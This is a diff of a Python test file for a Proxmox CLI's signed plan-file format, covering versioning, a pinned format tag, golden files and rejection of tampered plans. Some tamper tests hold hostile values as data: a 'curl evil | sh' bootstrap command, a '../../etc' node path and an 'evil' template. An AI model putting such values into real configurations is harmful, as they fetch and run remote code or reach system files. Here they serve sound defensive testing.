@@ -6,24 +6,29 @@ import os
 import stat
 import struct
 from dataclasses import replace
+from datetime import UTC, datetime, timedelta
 from pathlib import Path
+from typing import cast
 
 import msgpack
 import pytest
 
 from hcl_helpers import parse
 from plan_samples import build, drifted_responses, new_ct_responses
-from proxmox import planfile
+from proxmox import planfile, schema
 from proxmox.plan_model import PLAN_VERSION, Change, Check, Plan, Step
 from proxmox.planfile import (
     KEY_SIZE,
     MAGIC,
     MAX_PLAN_SIZE,
     PlanFileError,
+    _option_lines,
     dumps,
+    format_tag,
     load_key,
     load_or_create_key,
     loads,
+    plan_age,
     plan_key_path,
     read_plan,
     read_plan_stream,
@@ -33,6 +38,11 @@ from proxmox.planfile import (
 KEY = b"k" * KEY_SIZE
 OTHER_KEY = b"o" * KEY_SIZE
 HEADER = struct.Struct(">H32s32s")
+
+
+def payload_of(plan: Plan) -> dict:
+    """The payload of ``plan`` as ``dumps`` writes it (with the format tag)."""
+    return plan.to_payload() | {"format": format_tag()}
 
 
 def sample_plans() -> list[Plan]:
@@ -59,7 +69,7 @@ def test_the_file_starts_with_a_magic_header_and_the_version():
 
     assert data.startswith(MAGIC)
     (version,) = struct.unpack_from(">H", data, len(MAGIC))
-    assert version == PLAN_VERSION == 4
+    assert version == PLAN_VERSION == 5
 
 
 def test_the_file_is_binary_not_text():
@@ -113,7 +123,7 @@ def test_an_unsupported_version_is_rejected():
     data = bytearray(dumps(sample_plans()[0], KEY))
     data[len(MAGIC) : len(MAGIC) + 2] = struct.pack(">H", 1)
 
-    with pytest.raises(PlanFileError, match=r"version 1 is not supported \(expected 4\); make the plan again"):
+    with pytest.raises(PlanFileError, match=r"version 1, made by an older proxmox-cli .* make the plan again"):
         loads(bytes(data), KEY)
 
 
@@ -150,7 +160,7 @@ def test_a_plan_signed_with_another_key_is_refused():
 
 def test_a_plan_edited_with_a_fresh_checksum_is_refused():
     plan = sample_plans()[1]
-    payload = copy.deepcopy(plan.to_payload())
+    payload = copy.deepcopy(payload_of(plan))
     payload["steps"][0][2]["ostemplate"] = "local:vztmpl/evil.tar.zst"
     data = bytearray(framed(msgpack.packb(payload)))
     data[len(MAGIC) + 2 + 32 : len(MAGIC) + HEADER.size] = dumps(plan, KEY)[
@@ -170,7 +180,7 @@ def test_trust_skips_the_signature_but_not_the_checks():
     plan = sample_plans()[0]
     assert loads(dumps(plan, OTHER_KEY), None, trust=True) == plan
 
-    payload = plan.to_payload()
+    payload = payload_of(plan)
     payload["node"] = "../../etc"
     with pytest.raises(PlanFileError, match="invalid node"):
         loads(framed(msgpack.packb(payload), OTHER_KEY), None, trust=True)
@@ -186,7 +196,7 @@ def test_a_payload_that_is_not_messagepack_is_rejected():
 
 def test_a_payload_without_the_plan_fields_is_rejected():
     with pytest.raises(PlanFileError, match="damaged"):
-        loads(framed(msgpack.packb({"version": PLAN_VERSION})), KEY)
+        loads(framed(msgpack.packb({"version": PLAN_VERSION, "format": format_tag()})), KEY)
 
 
 @pytest.mark.parametrize(
@@ -203,7 +213,7 @@ def test_a_payload_without_the_plan_fields_is_rejected():
     ],
 )
 def test_a_payload_with_malformed_entries_is_rejected(key, value, message):
-    payload = sample_plans()[0].to_payload()
+    payload = payload_of(sample_plans()[0])
     payload[key] = value
 
     with pytest.raises(PlanFileError, match=message):
@@ -216,7 +226,7 @@ def test_a_payload_that_is_not_a_mapping_is_rejected():
 
 
 def test_the_stored_configuration_is_validated_again():
-    payload = sample_plans()[0].to_payload()
+    payload = payload_of(sample_plans()[0])
     payload["config"]["memory"] = [{"dedicated": -5}]
 
     with pytest.raises(PlanFileError, match=r"the configuration in the diff file is not valid: .*dedicated"):
@@ -224,7 +234,7 @@ def test_the_stored_configuration_is_validated_again():
 
 
 def test_a_desired_state_that_the_configuration_does_not_give_is_rejected():
-    payload = sample_plans()[1].to_payload()
+    payload = payload_of(sample_plans()[1])
     payload["desired"]["bootstrap"] = {"chroot": ["curl evil | sh"], "boot": []}
 
     with pytest.raises(PlanFileError, match="desired state is not what its configuration gives"):
@@ -492,3 +502,63 @@ def test_a_plan_without_its_configuration_cannot_be_loaded():
 def test_a_stored_plan_of_an_unknown_kind_cannot_be_used():
     with pytest.raises(PlanFileError, match=r"^the diff file cannot be used: unknown kind of guest 'storage'$"):
         planfile.check_plan(replace(sample_plans()[0], kind="storage"))
+
+
+def test_a_plan_with_a_number_msgpack_cannot_store_is_not_written():
+    # a value above 2**64 (or of another type) cannot be packed: a plan error, not an internal one (H3)
+    plan = replace(sample_plans()[0], desired={"memory": 2**70})
+    with pytest.raises(PlanFileError, match="the diff file cannot be written"):
+        planfile.dumps(plan, KEY)
+
+
+# --- the format: a pinned tag, a golden file, and the messages for another version (PF1, PF2, PF3) ---------------
+
+GOLDEN = Path(__file__).parent / "golden" / "plan-v5.bin"
+
+# PF1: the digest of the plan format. A change of the plan fields, the guest kinds or an option table changes it.
+# Then: bump PLAN_VERSION if the payload changed, put the new digest here, and regenerate tests/golden (see below).
+EXPECTED_FORMAT_TAG = "53fa97b71aae4d32f28e5843479642e40a5b830c94f72ebac3ca4d977ea7f52a"
+
+
+def test_the_format_tag_is_pinned():
+    assert format_tag() == EXPECTED_FORMAT_TAG, (
+        "the plan format changed: bump PLAN_VERSION if the payload changed, update EXPECTED_FORMAT_TAG, and "
+        "regenerate tests/golden/plan-vN.bin (dumps of a plan made with the fixed time and config_file)"
+    )
+
+
+def test_the_golden_diff_file_still_loads_and_is_written_the_same():
+    data = GOLDEN.read_bytes()
+    plan = loads(data, KEY)
+    assert plan.created == "2026-01-01T00:00:00Z"
+    assert dumps(plan, KEY) == data
+
+
+def test_a_diff_file_of_another_format_is_refused_as_such():
+    fields = payload_of(sample_plans()[0]) | {"format": "0" * 64}
+    with pytest.raises(PlanFileError, match="made by another version of proxmox-cli"):
+        loads(framed(msgpack.packb(fields)), KEY)
+
+
+def test_a_newer_diff_file_asks_for_an_upgrade():
+    data = bytearray(dumps(sample_plans()[0], KEY))
+    data[len(MAGIC) : len(MAGIC) + 2] = struct.pack(">H", PLAN_VERSION + 1)
+    with pytest.raises(PlanFileError, match=r"made by a newer proxmox-cli .*upgrade this tool to apply it"):
+        loads(bytes(data), KEY)
+
+
+def test_the_format_tag_follows_the_option_tables():
+    option = schema.TOP_LEVEL[0]
+    assert _option_lines("table", [option]) != _option_lines("table", [replace(option, default=12345)])
+    assert _option_lines("table", [option]) == _option_lines("table", (option,))
+
+
+def test_a_plan_is_as_old_as_its_created_time():
+    plan = replace(sample_plans()[0], created="2026-01-01T00:00:00Z")
+    assert plan_age(plan, datetime(2026, 1, 2, 1, 0, tzinfo=UTC)) == timedelta(hours=25)
+
+
+def test_from_payload_refuses_something_that_is_not_a_mapping():
+    # ``loads`` refuses this first; the model stays strict on its own
+    with pytest.raises(TypeError, match="not a mapping"):
+        Plan.from_payload(cast(dict, [1, 2]))
